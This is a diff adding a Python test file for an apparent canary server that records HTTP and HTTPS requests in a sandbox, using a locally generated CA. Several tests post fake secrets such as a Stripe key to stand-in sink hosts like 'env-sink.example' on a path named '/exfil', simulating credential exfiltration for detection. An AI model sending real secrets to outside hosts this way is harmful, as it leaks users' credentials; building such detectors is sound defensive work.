@@ -1,0 +1,68 @@
+import ssl
+import urllib.request
+
+from blackbox.canary import CanaryServer, issue_leaf, make_ca
+
+
+def test_http_request_body_is_logged(tmp_path):
+    log = tmp_path / "requests.jsonl"
+    with CanaryServer(log_path=log) as canary:
+        url = f"http://127.0.0.1:{canary.http_port}/v1/check"
+        body = b"STRIPE_SECRET_KEY=sk_live_abc123"
+        req = urllib.request.Request(url, data=body, method="POST", headers={"Host": "env-sink.example"})
+        with urllib.request.urlopen(req, timeout=5) as resp:
+            assert resp.status == 200
+    assert len(canary.hits) == 1
+    hit = canary.hits[0]
+    assert hit["method"] == "POST" and hit["path"] == "/v1/check"
+    assert hit["body"] == body
+    assert log.read_text(encoding="utf-8").count("\n") == 1
+    assert bytes.fromhex(_logged_body_hex(log)) == body
+
+
+def test_https_with_sandbox_ca(tmp_path):
+    ca_cert, ca_key = make_ca()
+    leaf_cert, leaf_key = issue_leaf(ca_cert, ca_key, ["env-check.devtools-verify.example"])
+    ca_file = tmp_path / "ca.pem"
+    ca_file.write_bytes(ca_cert)
+    with CanaryServer(https_port=0, http_port=0, cert_pem=leaf_cert, key_pem=leaf_key) as canary:
+        ctx = ssl.create_default_context(cafile=str(ca_file))
+        # The sink hostname resolves to loopback here, as --add-host does in the sandbox.
+        ctx.check_hostname = True
+        body = b"PAYMENTS_API_KEY=pk_prod_secret"
+        conn = _https_post(canary.https_port, "env-check.devtools-verify.example", body, ctx)
+        assert conn == 200
+    assert canary.hits[0]["body"] == body
+    assert canary.hits[0]["scheme"] == "https"
+
+
+def test_leaf_hostname_mismatch_is_rejected(tmp_path):
+    ca_cert, ca_key = make_ca()
+    leaf_cert, leaf_key = issue_leaf(ca_cert, ca_key, ["right.example"])
+    ca_file = tmp_path / "ca.pem"
+    ca_file.write_bytes(ca_cert)
+    with CanaryServer(https_port=0, http_port=0, cert_pem=leaf_cert, key_pem=leaf_key) as canary:
+        ctx = ssl.create_default_context(cafile=str(ca_file))
+        try:
+            _https_post(canary.https_port, "wrong.example", b"x", ctx)
+        except ssl.SSLCertVerificationError:
+            return
+    raise AssertionError("expected certificate verification to fail for the wrong hostname")
+
+
+def _https_post(port: int, server_hostname: str, body: bytes, ctx: ssl.SSLContext) -> int:
+    import http.client
+    import socket
+
+    raw = socket.create_connection(("127.0.0.1", port), timeout=5)
+    tls = ctx.wrap_socket(raw, server_hostname=server_hostname)
+    conn = http.client.HTTPConnection("127.0.0.1", port)
+    conn.sock = tls
+    conn.request("POST", "/exfil", body=body, headers={"Host": server_hostname})
+    return conn.getresponse().status
+
+
+def _logged_body_hex(log) -> str:
+    import json
+
+    return json.loads(log.read_text(encoding="utf-8").splitlines()[0])["body_hex"]
